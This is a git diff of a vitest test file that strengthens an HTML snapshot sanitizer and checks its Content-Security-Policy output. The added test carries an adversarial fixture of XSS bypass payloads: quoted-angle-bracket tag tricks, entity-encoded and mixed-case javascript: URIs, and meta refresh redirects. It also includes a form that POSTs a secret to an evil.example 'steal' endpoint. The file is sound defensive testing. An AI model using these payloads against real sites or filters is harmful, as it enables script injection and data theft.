@@ -2,7 +2,7 @@ import { describe, expect, it } from 'vitest';
 import { sanitizeSnapshotHtml } from '../sanitizeSnapshot';
 
 const EXPECTED_CSP_META =
-  '<meta http-equiv="Content-Security-Policy" content="default-src \'none\'; style-src \'unsafe-inline\'; script-src \'unsafe-inline\'; img-src data:;">';
+  '<meta http-equiv="Content-Security-Policy" content="default-src \'none\'; style-src \'unsafe-inline\'; script-src \'unsafe-inline\'; img-src data:; form-action \'none\'; base-uri \'none\';">';
 
 describe('sanitizeSnapshotHtml', () => {
   it('strips dangerous tags, external scripts/styles, javascript: URIs, and exfiltration APIs while injecting strict CSP', () => {
@@ -78,5 +78,54 @@ describe('sanitizeSnapshotHtml', () => {
     expect(out).toContain('data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=');
     expect(out).toContain("document.getElementById('title')");
     expect(out).toContain("el.dataset.ready = 'true'");
+  });
+
+  it('blocks quoted-angle-bracket tag bypasses, entity-encoded javascript: URIs, uppercase variants, and form/base tags', () => {
+    const adversarial = `<!DOCTYPE html>
+<html>
+  <head>
+    <META HTTP-EQUIV="refresh" CONTENT="0;url=https://evil.example/upper">
+    <meta name=">" http-equiv="refresh" content="0;url=https://evil.example/redirect">
+    <meta name=">" http-equiv="Content-Security-Policy" content="default-src *">
+    <base title=">" href="https://evil.example/">
+    <link title=">" rel="stylesheet" href="https://evil.example/evil.css">
+    <SCRIPT SRC="https://evil.example/upper.js"></SCRIPT>
+    <script title=">" src="https://evil.example/quoted-gt.js"></script>
+  </head>
+  <body>
+    <iframe srcdoc="<script>alert(1)</script>"></iframe>
+    <iframe title=">" src="https://evil.example/frame"></iframe>
+    <form action="https://evil.example/steal" method="POST">
+      <input name="secret" value="1">
+    </form>
+    <a href="JaVaScRiPt:alert(1)">Mixed</a>
+    <a href="&#106;avascript:alert(2)">Decimal entity</a>
+    <a href="&#x6a;avascript:alert(3)">Hex entity</a>
+    <a href="javascript&#58;alert(4)">Colon entity</a>
+    <a href="java&tab;script&colon;alert(5)">Named entities</a>
+    <a href="data:text/html,<script>alert(6)</script>">Data HTML</a>
+  </body>
+</html>`;
+
+    const out = sanitizeSnapshotHtml(adversarial);
+
+    expect(out).toContain(EXPECTED_CSP_META);
+    expect(out).toContain("form-action 'none'");
+    expect(out).toContain("base-uri 'none'");
+    expect(out).not.toMatch(/evil\.example/i);
+    expect(out).not.toMatch(/http-equiv\s*=\s*["']?refresh/i);
+    expect(out).not.toMatch(/default-src \*/i);
+    expect(out).not.toMatch(/<base\b/i);
+    expect(out).not.toMatch(/<link\b/i);
+    expect(out).not.toMatch(/<script\b/i);
+    expect(out).not.toMatch(/<iframe\b/i);
+    expect(out).not.toMatch(/<form\b/i);
+    expect(out).not.toMatch(/<\/form\b/i);
+    expect(out).not.toMatch(/&#106;avascript/i);
+    expect(out).not.toMatch(/&#x6a;avascript/i);
+    expect(out).not.toMatch(/javascript&#58;/i);
+    expect(out).not.toMatch(/java&tab;script&colon;/i);
+    expect(out).not.toMatch(/data:text\/html/i);
+    expect(out).not.toMatch(/JaVaScRiPt:/i);
   });
 });
